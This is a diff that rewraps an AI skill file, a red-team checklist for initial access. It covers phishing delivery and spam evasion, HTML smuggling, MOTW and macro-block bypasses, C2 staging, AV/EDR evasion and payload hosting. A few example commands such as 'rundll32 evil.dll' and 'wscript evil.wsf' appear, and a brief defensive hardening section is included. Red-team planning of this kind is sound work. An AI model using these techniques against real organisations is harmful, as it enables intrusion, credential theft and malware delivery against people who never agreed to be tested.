@@ -1,21 +1,30 @@
 # SKILL: Modern Initial Access
 
-**Before concluding a path is impossible, search first: web search, writeups, PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the technology. Record what you searched and what you found; only then may a hypothesis be deferred or killed..**
+**Before concluding a path is impossible, search first: web search, writeups,
+PoC/exploit repos, CVE/NVD, vendor docs — and your own knowledge of the
+technology. Record what you searched and what you found; only then may a
+hypothesis be deferred or killed..**
 
 ## Metadata
 
 - **Skill Name**: initial-access
 - **Folder**: offensive-initial-access
-- **Source**: <https://github.com/SnailSploit/offensive-checklist/blob/main/initial-access.md>
+- **Source**:
+  <https://github.com/SnailSploit/offensive-checklist/blob/main/initial-access.md>
 
 ## Description
 
-Initial access techniques checklist: phishing (spear/smishing), credential stuffing, exposed service exploitation, supply chain attacks, watering hole, VPN/RDP brute force, public-facing application exploitation. Maps to MITRE ATT&CK TA0001. Use when planning initial access phases of red team engagements.
+Initial access techniques checklist: phishing (spear/smishing), credential
+stuffing, exposed service exploitation, supply chain attacks, watering hole,
+VPN/RDP brute force, public-facing application exploitation. Maps to MITRE
+ATT&CK TA0001. Use when planning initial access phases of red team engagements.
 
 ## Trigger Phrases
 
 Use this skill when the conversation involves any of:
-`initial access, phishing, spear phishing, credential stuffing, exposed service, supply chain, watering hole, VPN brute force, RDP attack, MITRE TA0001, initial foothold`
+`initial access, phishing, spear phishing, credential stuffing, exposed service,
+supply chain, watering hole, VPN brute force, RDP attack, MITRE TA0001, initial
+foothold`
 
 ## Instructions for Claude
 
@@ -39,88 +48,145 @@ When this skill is active:
 
 - Email with malware attached/linked
   - Most attacks using attached malware won't work
-  - Out of the box protection may not cover `PDF, ISO, IMG, HTML, SVG, PPTM, PPSM, ACCDE`
+  - Out of the box protection may not cover `PDF, ISO, IMG, HTML, SVG, PPTM,
+    PPSM, ACCDE`
   - Most URL-based attacks do work
   - domain's reputation, age, category should be sound
   - domain should use https
   - limit number of GET elements and their names
   - use HTML Smuggling to evade
-  - get your domain warmed up (send some legitimate emails first with no attachment and links)
-  - Advanced attacks may involve delivering backdoored trusted applications (e.g., older Electron apps with V8 exploits) via phishing to bypass application control like WDAC.
+  - get your domain warmed up (send some legitimate emails first with no
+    attachment and links)
+  - Advanced attacks may involve delivering backdoored trusted applications
+    (e.g., older Electron apps with V8 exploits) via phishing to bypass
+    application control like WDAC.
 - Spear-phishing/ phishing / stealing valid credentials
-  - Check your mail with [Phishious](https://github.com/CanIPhish/Phishious) before sending it to your victim
-  - use [decode-spam-headers](https://github.com/mgeeky/decode-spam-headers) to analyze returned SMTP headers
-  - Be aware that default Microsoft Office settings now block macros in files downloaded from the internet (marked with `MOTW`). Success often requires significant social engineering to convince users to bypass these protections or using alternative delivery methods (e.g., containers that don't propagate `MOTW`, signed add-ins).
+  - Check your mail with [Phishious](https://github.com/CanIPhish/Phishious)
+    before sending it to your victim
+  - use [decode-spam-headers](https://github.com/mgeeky/decode-spam-headers) to
+    analyze returned SMTP headers
+  - Be aware that default Microsoft Office settings now block macros in files
+    downloaded from the internet (marked with `MOTW`). Success often requires
+    significant social engineering to convince users to bypass these protections
+    or using alternative delivery methods (e.g., containers that don't propagate
+    `MOTW`, signed add-ins).
   - images and link increase spam score, be wary of it
   - don't use `no-reply` like usernames
   - send through `GoPhis -> AWS SOCAT :587 -> smtp.gmail.com -> @target.com`
   - link to websites on trusted domains, like cloud-facing resources
   - make sure your webserver blocks automated bots
-- Deep‑fake voice or video social‑engineering calls (help‑desk or executive impersonation) to obtain password resets or approve MFA prompts. Generative‑AI tools make cloning voices trivial.
-- Business Email Compromise (BEC) / OAuth consent phishing that targets finance or vendor‑portal users, yielding cloud‑token access even where MFA is enabled.
-- Malicious OneNote `.one` attachments and OneDrive "Add to Shortcut" abuse: embedded HTA/JS payloads bypass Office macro blocking and spread via cloud sync.
-- Excel blocks untrusted Internet-origin XLL add-ins by default (M365, 2023+). Smuggled XLLs inside containers may still be blocked once MOTW propagates.
-- Malicious browser extensions (Chrome, Edge, Firefox) delivered through fake Web Store listings; hijack session cookies or inject scripts into authenticated SaaS sessions.
-- attackers register malicious cloud apps and trick users into granting scopes, giving token-based access that bypasses MFA
+- Deep‑fake voice or video social‑engineering calls (help‑desk or executive
+  impersonation) to obtain password resets or approve MFA prompts. Generative‑AI
+  tools make cloning voices trivial.
+- Business Email Compromise (BEC) / OAuth consent phishing that targets finance
+  or vendor‑portal users, yielding cloud‑token access even where MFA is enabled.
+- Malicious OneNote `.one` attachments and OneDrive "Add to Shortcut" abuse:
+  embedded HTA/JS payloads bypass Office macro blocking and spread via cloud
+  sync.
+- Excel blocks untrusted Internet-origin XLL add-ins by default (M365, 2023+).
+  Smuggled XLLs inside containers may still be blocked once MOTW propagates.
+- Malicious browser extensions (Chrome, Edge, Firefox) delivered through fake
+  Web Store listings; hijack session cookies or inject scripts into
+  authenticated SaaS sessions.
+- attackers register malicious cloud apps and trick users into granting scopes,
+  giving token-based access that bypasses MFA
 - Reusing stolen credentials against external single factor VPN, gateways, etc
 - Password Spraying against Office365, custom login pages, VPN gateways
 - Exposed RDP with weak credentials and lacking controls
-- Unpatched known vulnerable perimeter device, application bugs, default credentials, etc
+- Unpatched known vulnerable perimeter device, application bugs, default
+  credentials, etc
 - Rarely HID-emulating USB sticks
-- WiFi Evil Twin -> Route WPA2 Enterprise -> NetNTLMv2 hash cracking -> authenticated network access -> Responder
+- WiFi Evil Twin -> Route WPA2 Enterprise -> NetNTLMv2 hash cracking ->
+  authenticated network access -> Responder
 - Plugging into on-premises LAN -> Responder/mitm6/Ldaprelayx
-- SEO poisoning / paid‑search malvertising (e.g., fake PuTTY & WinSCP ads, dominant loader delivery 2024–25) and "quishing" PDFs whose QR codes redirect victims to mobile OAuth login pages
-- Consent‑/token‑phishing and Adversary‑in‑the‑Middle (AiTM) proxy kits that steal OAuth session cookies or proxy MFA (e.g., EvilProxy, Tycoon, Dadsec). These vectors bypass MFA by tricking users into granting access to rogue Azure AD / Google Workspace apps.
+- SEO poisoning / paid‑search malvertising (e.g., fake PuTTY & WinSCP ads,
+  dominant loader delivery 2024–25) and "quishing" PDFs whose QR codes redirect
+  victims to mobile OAuth login pages
+- Consent‑/token‑phishing and Adversary‑in‑the‑Middle (AiTM) proxy kits that
+  steal OAuth session cookies or proxy MFA (e.g., EvilProxy, Tycoon, Dadsec).
+  These vectors bypass MFA by tricking users into granting access to rogue Azure
+  AD / Google Workspace apps.
 - Supply‑chain compromise of developer ecosystems:
   - malicious NPM / PyPI typosquat packages
   - poisoned GitHub Actions or CI/CD secrets exfiltration
-  - container‑registry deception (imageless Docker Hub repos or `curl | bash` installers).
+  - container‑registry deception (imageless Docker Hub repos or `curl | bash`
+    installers).
   - First contact often occurs on developer workstations.
-- Mass‑exploited perimeter and edge‑device zero‑days (e.g., Ivanti Connect Secure (such as CVE-2023-46805, CVE-2024-21887), MOVEit Transfer (such as CVE-2023-34362), Citrix Bleed) enabling unauthenticated remote code execution **before** credentials come into play. Maintain a live "current CVEs exploited‑in‑the‑wild" table and apply virtual patching/WAF rules where upgrades lag.
+- Mass‑exploited perimeter and edge‑device zero‑days (e.g., Ivanti Connect
+  Secure (such as CVE-2023-46805, CVE-2024-21887), MOVEit Transfer (such as
+  CVE-2023-34362), Citrix Bleed) enabling unauthenticated remote code execution
+  **before** credentials come into play. Maintain a live "current CVEs
+  exploited‑in‑the‑wild" table and apply virtual patching/WAF rules where
+  upgrades lag.
 - Cloud & Kubernetes misconfigurations:
   - exposed S3 buckets allowing upload‑then‑execute objects
   - SSRF into EC2 IMDSv1 or GCP metadata to steal instance credentials
-  - open Kubernetes API/Argo CD dashboards, and leaked Azure SAS tokens that grant cross‑tenant data extraction.
-  - OIDC Workload Identity Federation exposed: stolen GKE/EKS service‑account tokens grant cross‑cluster privilege escalation.
-  - AWS STS credentials embedded in shareable URLs (`GetFederationToken`, presigned S3, etc.) leak temporary keys to attackers.
+  - open Kubernetes API/Argo CD dashboards, and leaked Azure SAS tokens that
+    grant cross‑tenant data extraction.
+  - OIDC Workload Identity Federation exposed: stolen GKE/EKS service‑account
+    tokens grant cross‑cluster privilege escalation.
+  - AWS STS credentials embedded in shareable URLs (`GetFederationToken`,
+    presigned S3, etc.) leak temporary keys to attackers.
 - Mobile initial‑access vectors:
   - smishing or WhatsApp/Telegram lures
   - QR‑code invoice/resumé phishing that lands on mobile browsers
-  - rogue Mobile Device Management (MDM) enrolment profiles granting full device admin.
-  - Passkey/WebAuthn phishing pages that spoof the biometric prompt to hijack FIDO sessions.
-  - Sideload invitations via fake Apple TestFlight or Test Fairy links deliver malicious iOS/Android apps outside official store review.
+  - rogue Mobile Device Management (MDM) enrolment profiles granting full device
+    admin.
+  - Passkey/WebAuthn phishing pages that spoof the biometric prompt to hijack
+    FIDO sessions.
+  - Sideload invitations via fake Apple TestFlight or Test Fairy links deliver
+    malicious iOS/Android apps outside official store review.
 - Collaboration‑app abuse:
   - malicious Microsoft Teams/Slack/Discord apps with overbroad OAuth scopes
   - slash‑command token vacuum
   - SharePoint Framework (SPFx) app sideloading
   - Discord/Telegram CDN links hosting first‑stage binaries.
-- If WinRM over HTTPS (WinRMS, port 5986) is enabled (it's not by default) and its Channel Binding setting remains at the default "Relaxed", it becomes vulnerable to NTLM relay attacks. Relayed credentials (e.g., from coerced HTTP/SMB/LDAP) can grant RCE. Ironically, enabling WinRMS to "harden" a system by disabling HTTP WinRM (port 5985, which _is_ relay-resistant due to internal encryption) can introduce this vulnerability. Key technical details:
-  - Standard WinRM (port 5985) uses HTTP with SPNEGO; channel binding is enabled by default, so NTLM relay fails unless the attacker controls TLS.
-  - WinRMS (port 5986) runs over HTTPS; if `CbtHardeningLevel` is not set to **Strict**, credentials can still be relayed despite TLS.
-  - Channel Binding (CBT) can be set to None (disabled), Relaxed (optional), or Strict (required)
-  - Mitigation: `winrm set winrm/config/service/auth '@{CbtHardeningLevel="Strict"}'`
-  - Prefer Kerberos or certificate-based auth for WinRM; monitor and reduce NTLM usage.
-- Exploiting misconfigured Power Platform services (e.g., Power Apps with overly permissive shared connections or abusing Power Query for native SQL execution against on-prem data gateways).
+- If WinRM over HTTPS (WinRMS, port 5986) is enabled (it's not by default) and
+  its Channel Binding setting remains at the default "Relaxed", it becomes
+  vulnerable to NTLM relay attacks. Relayed credentials (e.g., from coerced
+  HTTP/SMB/LDAP) can grant RCE. Ironically, enabling WinRMS to "harden" a system
+  by disabling HTTP WinRM (port 5985, which _is_ relay-resistant due to internal
+  encryption) can introduce this vulnerability. Key technical details:
+  - Standard WinRM (port 5985) uses HTTP with SPNEGO; channel binding is enabled
+    by default, so NTLM relay fails unless the attacker controls TLS.
+  - WinRMS (port 5986) runs over HTTPS; if `CbtHardeningLevel` is not set to
+    **Strict**, credentials can still be relayed despite TLS.
+  - Channel Binding (CBT) can be set to None (disabled), Relaxed (optional), or
+    Strict (required)
+  - Mitigation: `winrm set winrm/config/service/auth
+    '@{CbtHardeningLevel="Strict"}'`
+  - Prefer Kerberos or certificate-based auth for WinRM; monitor and reduce NTLM
+    usage.
+- Exploiting misconfigured Power Platform services (e.g., Power Apps with overly
+  permissive shared connections or abusing Power Query for native SQL execution
+  against on-prem data gateways).
 
 ### Command & Control
 
-- Use a two-stage [Mythic C2](https://github.com/its-a-feature/Mythic) as our command and control
-- Stage one should be lean and hard to detect, it would be used for situational awareness
-  - [Merlin](https://github.com/MythicAgents/merlin) for Linux (no upstream commits since 2023, still functional)
-  - [Poseidon](https://github.com/MythicAgents/poseidon) + [Apfell](https://github.com/MythicAgents/apfell) for macOS
-  - [Apollo](https://github.com/MythicAgents/Apollo) in shellcode form for Windows
+- Use a two-stage [Mythic C2](https://github.com/its-a-feature/Mythic) as our
+  command and control
+- Stage one should be lean and hard to detect, it would be used for situational
+  awareness
+  - [Merlin](https://github.com/MythicAgents/merlin) for Linux (no upstream
+    commits since 2023, still functional)
+  - [Poseidon](https://github.com/MythicAgents/poseidon) +
+    [Apfell](https://github.com/MythicAgents/apfell) for macOS
+  - [Apollo](https://github.com/MythicAgents/Apollo) in shellcode form for
+    Windows
     - to get rid of apollo console
     - open it via `detect-it-easy`, select `pe` and uncheck `readonly`
     - then select `WINDOWS_GUI` in `Subsystem` inside `IMAGE_OPTIONAL_HEADER`
     - also notice apollo is a 32-bit executable
-  - also checkout [Nimplant](https://github.com/MythicAgents/Nimplant) or [others](https://mythicmeta.github.io/overview/)
+  - also checkout [Nimplant](https://github.com/MythicAgents/Nimplant) or
+    [others](https://mythicmeta.github.io/overview/)
   - [Nighthawk](https://nighthawkc2.io/evanesco/)
 - Stage two should be in-memory, inline-execute and feature reach
   - Nighthawk, Cobalt Strike, etc
 
 ### Exec/DLL to SHELLCODE
 
-For detailed information on converting executables and DLLs to shellcode, including:
+For detailed information on converting executables and DLLs to shellcode,
+including:
 
 - Embedding shellcode into loaders
 - Backdooring legitimate PE executables
@@ -173,21 +239,32 @@ See the [EDR Evasion documentation](/exploit/edr.md)
 ### Defensive quick‑wins
 
 - Email/web controls
-  - Enable Microsoft Defender for Office 365 Safe Links and Safe Attach (or vendor equivalent).
+  - Enable Microsoft Defender for Office 365 Safe Links and Safe Attach (or
+    vendor equivalent).
   - Block direct download of executable formats; detonate unknowns in sandbox.
 - Office hardening
-  - Keep "Block macros from the Internet (MOTW)" enforced; prefer trusted locations.
+  - Keep "Block macros from the Internet (MOTW)" enforced; prefer trusted
+    locations.
   - Block XLL add‑ins, unsigned COM add‑ins, and legacy Excel 4.0 macros
-  - ASR rules: Block Office child processes; Block Win32 API calls from Office; Block executable content from email and webmail; Block credential stealing from LSASS.
+  - ASR rules: Block Office child processes; Block Win32 API calls from Office;
+    Block executable content from email and webmail; Block credential stealing
+    from LSASS.
 - Browser/extension control
-  - Enforce extension allowlists (Chrome/Edge/Firefox policy); disable developer mode on managed devices.
+  - Enforce extension allowlists (Chrome/Edge/Firefox policy); disable developer
+    mode on managed devices.
 - Identity & auth
-  - Enforce MFA; restrict OAuth app consent (publisher verification + admin consent workflows); tenant restrictions.
-  - Prefer phishing‑resistant MFA (FIDO2/CTAP); block legacy/basic auth; monitor device‑code flow abuse.
+  - Enforce MFA; restrict OAuth app consent (publisher verification + admin
+    consent workflows); tenant restrictions.
+  - Prefer phishing‑resistant MFA (FIDO2/CTAP); block legacy/basic auth; monitor
+    device‑code flow abuse.
 - Endpoint policies
-  - WDAC/Smart App Control or application allow‑listing for untrusted installers (MSI/MSIX/ClickOnce).
-  - Monitor and restrict PowerShell Constrained Language Mode exceptions; log script block.
-  - For WinRM: prefer Kerberos/certificate auth; set WinRMS channel binding to Strict: `winrm set winrm/config/service/auth '@{CbtHardeningLevel="Strict"}'`.
+  - WDAC/Smart App Control or application allow‑listing for untrusted installers
+    (MSI/MSIX/ClickOnce).
+  - Monitor and restrict PowerShell Constrained Language Mode exceptions; log
+    script block.
+  - For WinRM: prefer Kerberos/certificate auth; set WinRMS channel binding to
+    Strict: `winrm set winrm/config/service/auth
+    '@{CbtHardeningLevel="Strict"}'`.
 
 ## Security Controls Evasion
 
@@ -207,11 +284,15 @@ See the [EDR Evasion documentation](/exploit/edr.md)
 
 - sensitive on
   - Domain categorisation, maturity, `whois` examination
-  - Presence on real-time blocking lists, threat intelligence feeds, virustotal-alike databases
+  - Presence on real-time blocking lists, threat intelligence feeds,
+    virustotal-alike databases
   - SSL/TLS certificate contents
 - can be evaded via
-  - high reputation domains (Domain fronting CDN like azure edge CDN, Cloud-based resources like AWS lambda or azure blob storage, personal cloud drives)
-  - use [Talos Intelligence](https://talosintelligence.com/reputation_center/) to check reputation
+  - high reputation domains (Domain fronting CDN like azure edge CDN,
+    Cloud-based resources like AWS lambda or azure blob storage, personal cloud
+    drives)
+  - use [Talos Intelligence](https://talosintelligence.com/reputation_center/)
+    to check reputation
   - AWS is dumber than Azure, use it
 
 ### Endpoint Defense Evasion
@@ -222,12 +303,16 @@ See the [EDR Evasion documentation](/exploit/edr.md)
   - static signatures
   - heuristic signatures
   - behavioural signatures
-  - trigger events `on-demand -> on-write -> on-access -> on-execute -> real-time`
-  - proactive protection of them is weaker due to low false-positive, low impact and high stability requirements
+  - trigger events `on-demand -> on-write -> on-access -> on-execute ->
+    real-time`
+  - proactive protection of them is weaker due to low false-positive, low impact
+    and high stability requirements
     - before-exec: mainly cloud-reputation based examination
-    - before-exec: machine learning evaluation focusing on hand-picked characteristics
+    - before-exec: machine learning evaluation focusing on hand-picked
+      characteristics
     - on-exec: simulating entry point and first N instructions
-    - on-exec: memory scanner sweeping process virtual memory allocations for presence of signatured threats
+    - on-exec: memory scanner sweeping process virtual memory allocations for
+      presence of signatured threats
   - steps
     - static analysis
     - heuristic analysis
@@ -238,7 +323,8 @@ See the [EDR Evasion documentation](/exploit/edr.md)
 - can be evaded via
   - static analysis by writing custom malware
   - heuristic analysis by smartly blending-in with our payload
-  - cloud reputation by backdooring legitimate binaries, devising malware in containers (PDF, Office docs), sticking to DLLs
+  - cloud reputation by backdooring legitimate binaries, devising malware in
+    containers (PDF, Office docs), sticking to DLLs
   - automated sandboxing by environmental keying (only execute if something)
   - ML analysis by trial and error, hard to combat
   - emulation by time-delaying, environmental keying
@@ -265,7 +351,9 @@ See the [EDR Evasion documentation](exploit/edr.md).
 
 ### Windows Defender Bypass Techniques
 
-For detailed information on Windows Defender bypass techniques, including ASR bypasses and custom detection rules evasion, see the [EDR Evasion documentation](exploit/edr.md).
+For detailed information on Windows Defender bypass techniques, including ASR
+bypasses and custom detection rules evasion, see the [EDR Evasion
+documentation](exploit/edr.md).
 
 ## Hosting Payloads
 
@@ -274,15 +362,19 @@ For detailed information on Windows Defender bypass techniques, including ASR by
   - Have SSL/TLS certificate signed by trusted authority
   - Hard to be blocked by target (cloud based)
 - Example
-  - Cloud-based file storage: Office365 OneDrive, SharePoint, AWS S3, MS Azure Storage, Google Drive, FireBase Storage
-  - CDN: Azure Edge CDN, StackPath, Fastly, Akamai, Google Cloud AppSpot, HerokuApp
+  - Cloud-based file storage: Office365 OneDrive, SharePoint, AWS S3, MS Azure
+    Storage, Google Drive, FireBase Storage
+  - CDN: Azure Edge CDN, StackPath, Fastly, Akamai, Google Cloud AppSpot,
+    HerokuApp
   - Serverless Endpoints: AWS Lambda, CloudFlare Workers, DigitalOcean Apps
 - use [LOTS Project](https://lots-project.com/) for help
 - use [LOLBINS](https://lolbas-project.github.io/)
   - prefer DLL over EXE
   - indirect execution to circumvent EDR/AV
   - DLL Side-Loading / DLL Hijacking / COM Hijacking / XLL
-- check [Microsoft Block Rules](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/windows-defender-application-control/design/applications-that-can-bypass-wdac) to better circumvent defender
+- check [Microsoft Block
+  Rules](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/windows-defender-application-control/design/applications-that-can-bypass-wdac)
+  to better circumvent defender
 
 ## Infection Vectors and Chains
 
@@ -294,13 +386,17 @@ For detailed information on Windows Defender bypass techniques, including ASR by
   - Unsigned apps (gets through with few clicks)
   - Office Macros + `.SLK` Excel4 macros (constrained by gatekeeper)
   - you can use [Mystikal](https://github.com/D00MFist/Mystikal)
-- Use `LNK, CHM, CPL, DLL, MSI, HTML, SVG`; hold `Office w/macros, ISO, VHD, XSL`.
+- Use `LNK, CHM, CPL, DLL, MSI, HTML, SVG`; hold `Office w/macros, ISO, VHD,
+  XSL`.
 
 #### Windows Script Host
 
 - VBE, VBS, JSE, JS, XSL, HTA, WSF
-- Mostly well detected and subject to AMSI detection. **Effectiveness significantly reduced for Office macros due to default security settings blocking macros from the internet (`MOTW`).**
-- Viable strategies for WSH scripts (often requiring MOTW bypass or user interaction):
+- Mostly well detected and subject to AMSI detection. **Effectiveness
+  significantly reduced for Office macros due to default security settings
+  blocking macros from the internet (`MOTW`).**
+- Viable strategies for WSH scripts (often requiring MOTW bypass or user
+  interaction):
   - File Dropper
     - download a file from internet/ UNC share or unpack from itself
     - save the file onto workstation
@@ -309,17 +405,21 @@ For detailed information on Windows Defender bypass techniques, including ASR by
     - a way to deserialize and run `.NET` executables in-memory
     - use BinaryFormatter to deserialize them
   - XSL TransformNode
-    - simple technique to run XSL/XML files in-memory while maintaining low IOC footprint
+    - simple technique to run XSL/XML files in-memory while maintaining low IOC
+      footprint
   - XLAM Dropper
     - Macro-enabled excel add-in file
-    - when dropped to `%APPDATA%\Microsoft\Excel\XLSTART`, they are auto-executed when starting excel
+    - when dropped to `%APPDATA%\Microsoft\Excel\XLSTART`, they are
+      auto-executed when starting excel
   - Microsoft Compiled Help Messages
     - can be used to run a system command whenever user browses into them
     - some used to run VBS or quietly install MSI
   - LNK
     - EXE/ZIP embedded into LNK
     - can be polyglot-ted with `HTA/ISO/PDF/ZIP/RAR/7z`
-    - use icons to weaponize, inspect with [LEcmd](https://github.com/EricZimmerman/LECmd) to make sure not disclosing MAC & hostname
+    - use icons to weaponize, inspect with
+      [LEcmd](https://github.com/EricZimmerman/LECmd) to make sure not
+      disclosing MAC & hostname
     - always run through a LOLBIN like `conhost.exe`
   - HTML Smuggling
     - body `onload` callback
@@ -332,11 +432,16 @@ For detailed information on Windows Defender bypass techniques, including ASR by
       - invoke `URL.createObjectURL()` and set `<a href="...">`
       - set download name via `<a>.download`
       - programmatically click the anchor to trigger the download
-    - use [detect-headless](https://github.com/infosimples/detect-headless) to identify sandboxes
+    - use [detect-headless](https://github.com/infosimples/detect-headless) to
+      identify sandboxes
     - run anti-headless logic after some time elapses
-    - Can bypass most secure gateways, but the downloaded file (e.g., ISO, ZIP, LNK, document) still faces endpoint scrutiny. **If the smuggled file relies on macros (e.g., `.docm`), it will likely be blocked by default Office security unless the user explicitly enables content.**
+    - Can bypass most secure gateways, but the downloaded file (e.g., ISO, ZIP,
+      LNK, document) still faces endpoint scrutiny. **If the smuggled file
+      relies on macros (e.g., `.docm`), it will likely be blocked by default
+      Office security unless the user explicitly enables content.**
   - COM Hijack
-- every VBA strategy requires launcher **and often needs to overcome default macro security blocks**:
+- every VBA strategy requires launcher **and often needs to overcome default
+  macro security blocks**:
   - `WScript.Shell`
   - `WMI Win32_Process::Create`
   - `Shell(...)`
@@ -347,15 +452,21 @@ For detailed information on Windows Defender bypass techniques, including ASR by
 #### Containerized Malware
 
 - Files downloaded from internet have Mark of the Web(`MOTW`) taint flag
-- **Default Behavior:** Office documents having `MOTW` flag have their macros blocked by default, preventing automatic execution. This is a major mitigation against traditional macro-based attacks.
-- You can download it from intranet or trusted locations to circumvent this (less common for initial access).
-- Some container file formats do not propagate `MOTW` flag to inner files when extracted, providing a potential bypass:
+- **Default Behavior:** Office documents having `MOTW` flag have their macros
+  blocked by default, preventing automatic execution. This is a major mitigation
+  against traditional macro-based attacks.
+- You can download it from intranet or trusted locations to circumvent this
+  (less common for initial access).
+- Some container file formats do not propagate `MOTW` flag to inner files when
+  extracted, providing a potential bypass:
   - ISO / IMG
   - 7zip
   - CAB
   - VHD / VHDX
   - WIM
-  - check [MOTW Comparison](https://github.com/nmantani/archiver-MOTW-support-comparison) to make sure
+  - check [MOTW
+    Comparison](https://github.com/nmantani/archiver-MOTW-support-comparison) to
+    make sure
 
 > [!Note]
 > (Windows 11 22H2+): ISOs opened via double-click in Explorer inherit MOTW. Using `Mount-DiskImage` via PowerShell typically avoids propagation; validate on your build.
@@ -366,19 +477,27 @@ For detailed information on Windows Defender bypass techniques, including ASR by
   - Spear-Phishing
   - Link in mail or Link in PDF
   - HTML Smuggling drops ISO or ZIP
-  - ZIP contains `RTLO`‑tricked `.EXE` disguised as `.PDF` being legit 7‑Zip executable
-    - `.PDF.EXE` when clicked, sideloads benign `vcruntime140.dll` that imports evil `7za.dll`
+  - ZIP contains `RTLO`‑tricked `.EXE` disguised as `.PDF` being legit 7‑Zip
+    executable
+    - `.PDF.EXE` when clicked, sideloads benign `vcruntime140.dll` that imports
+      evil `7za.dll`
   - ISO contains `LNK` + DLL
     - `.LNK` runs `rundll32 evil.dll,SomeExport`
-- **Delivery** - convey your chain (HTML smuggling drop in drive-by download fashion)
+- **Delivery** - convey your chain (HTML smuggling drop in drive-by download
+  fashion)
 - **Container** - archive bundling all infection files
   - `ISO/IMG/ZIP` can contain hidden files
 - **Trigger** - some way to run our payload (`LNK/CHM`)
 - **Payload** - our malware
-  - **Note:** Macro-enabled office documents (`.docm`, `.xlsm`) are less reliable for initial execution due to `MOTW` blocks unless combined with social engineering or specific bypasses.
-  - can be macro-enabled office document with `MOTW` stripped (e.g., delivered inside a container like ISO/VHD)
-  - `DLL/CPL/XLL` to be loaded by trigger directly or indirectly with LOLBIN (XLLs also subject to `MOTW` blocking if downloaded directly)
-  - `XLAM` to be copied to `XLSTART` for persistence & abusing office trusted path
+  - **Note:** Macro-enabled office documents (`.docm`, `.xlsm`) are less
+    reliable for initial execution due to `MOTW` blocks unless combined with
+    social engineering or specific bypasses.
+  - can be macro-enabled office document with `MOTW` stripped (e.g., delivered
+    inside a container like ISO/VHD)
+  - `DLL/CPL/XLL` to be loaded by trigger directly or indirectly with LOLBIN
+    (XLLs also subject to `MOTW` blocking if downloaded directly)
+  - `XLAM` to be copied to `XLSTART` for persistence & abusing office trusted
+    path
   - `MSI/MSP` to run during silent installation (`MOTW` stripped)
   - `VbaProject.OTM` for outlook persistence
   - `.EXE + .DLL` executing through side-loading attack
@@ -419,7 +538,12 @@ cmd /c wscript evil.wsf | decoy.pdf
 
 ## VBA Infection Strategies
 
-- **Important Note:** The effectiveness of traditional VBA macro execution on document open (`AutoOpen`, `Document_Open`) is significantly diminished due to Microsoft's default security policy blocking macros in files downloaded from the internet (`MOTW`). Successful execution often requires social engineering to have the user explicitly trust the document/location or alternative execution methods (like COM hijacking triggered later, Add-Ins, etc.).
+- **Important Note:** The effectiveness of traditional VBA macro execution on
+  document open (`AutoOpen`, `Document_Open`) is significantly diminished due to
+  Microsoft's default security policy blocking macros in files downloaded from
+  the internet (`MOTW`). Successful execution often requires social engineering
+  to have the user explicitly trust the document/location or alternative
+  execution methods (like COM hijacking triggered later, Add-Ins, etc.).
 - `Alt+F11IM` - quickly inserts VBA module into a document
 - abuse path
   - execute
@@ -432,20 +556,26 @@ cmd /c wscript evil.wsf | decoy.pdf
 
 ### Attack Surface Reduction Rules
 
-- Set of policies enforced by Microsoft Defender Exploit Guard attempting to contain malicious activities
+- Set of policies enforced by Microsoft Defender Exploit Guard attempting to
+  contain malicious activities
 - [Defender ASR Rules](https://adamsvoboda.net/extracting-asr-rules/)
 - [ExtractedDefender](https://github.com/HackingLZ/ExtractedDefender)
-- [commial ASR](https://github.com/commial/experiments/tree/master/windows-defender/ASR)
+- [commial
+  ASR](https://github.com/commial/experiments/tree/master/windows-defender/ASR)
 
 ### Execute
 
-- Most basic strategy is to simply run some command with LOLBIN. **Subject to macro execution policies.**
-- Avoid running immediately; prefer persistence. Consider COM/DLL hijacking and always use LOLBINs.
+- Most basic strategy is to simply run some command with LOLBIN. **Subject to
+  macro execution policies.**
+- Avoid running immediately; prefer persistence. Consider COM/DLL hijacking and
+  always use LOLBINs.
 - useful ones
   - `Wscript.Shell.Exec` - prefix with `obf_` to facilitate later obfuscation
   - `InvokeVerbEx` - evades detection but sometimes doesn't work with LOLBIN
   - `RDS.DataSpace` - supposed to be obsolete, but still works
-- use [AMSITools](https://gist.github.com/mgeeky/013b16a3e4a88b6022d3d7dbfe3d6f6f) to review AMSI events
+- use
+  [AMSITools](https://gist.github.com/mgeeky/013b16a3e4a88b6022d3d7dbfe3d6f6f)
+  to review AMSI events
 
 ```bash
 # evade ASR
@@ -478,11 +608,14 @@ End Sub
 
 ### DotNetToJScript
 
-- `DotNetToJScript` - runs `.NET` assemblies in-memory through `Assembly.Load`. **Still requires the initial VBA/JScript execution, which is often blocked.**
+- `DotNetToJScript` - runs `.NET` assemblies in-memory through `Assembly.Load`.
+  **Still requires the initial VBA/JScript execution, which is often blocked.**
 
 ### File Dropper
 
-- Deadly as long as AV/EDR not detect our dropped payload `OnWrite`. **The initial macro execution to drop the file is the primary hurdle due to default security.**
+- Deadly as long as AV/EDR not detect our dropped payload `OnWrite`. **The
+  initial macro execution to drop the file is the primary hurdle due to default
+  security.**
 - files can be pulled from
   - internet
   - office file structures
@@ -490,7 +623,10 @@ End Sub
 
 ### COM Hijack
 
-- Plants dodgy COM server via registry key in `HKCU` that overrides `HKLM` system defaults. **This is a persistence/later execution technique, bypassing the initial macro block issue, but the initial planting still needs to occur.**
+- Plants dodgy COM server via registry key in `HKCU` that overrides `HKLM`
+  system defaults. **This is a persistence/later execution technique, bypassing
+  the initial macro block issue, but the initial planting still needs to
+  occur.**
 - create registry key structure using VBA
 - drop a DLL file to HDD
 - wait until system/application picks that COM object up and instantiate it
@@ -498,11 +634,14 @@ End Sub
 - implement single-instance / single-run logic
 - don't hijack `MMDeviceEnumerator`, user sees issues
 - use `CacheTask` -> `{0358B920-0AC7-98F4-58E32CD89148}`
-- learn more [here](https://gist.github.com/mgeeky/7d2f8363f5e8961daa51b56869101a8a)
+- learn more
+  [here](https://gist.github.com/mgeeky/7d2f8363f5e8961daa51b56869101a8a)
 
 ### Lures
 
-- Present plausible pretext that gets removed after macros run ( like `docusign` or adjust to your version). **Modern lures often need to convince the user to click "Enable Content" or move the file to a trusted location.**
+- Present plausible pretext that gets removed after macros run ( like `docusign`
+  or adjust to your version). **Modern lures often need to convince the user to
+  click "Enable Content" or move the file to a trusted location.**
 - we can leverage shapes (images, text boxes, macro cycles through them)
 - big blob of shellcode embedded in VBA stands out
 - we can use
@@ -515,11 +654,15 @@ End Sub
 
 ### Alternative AutoRuns
 
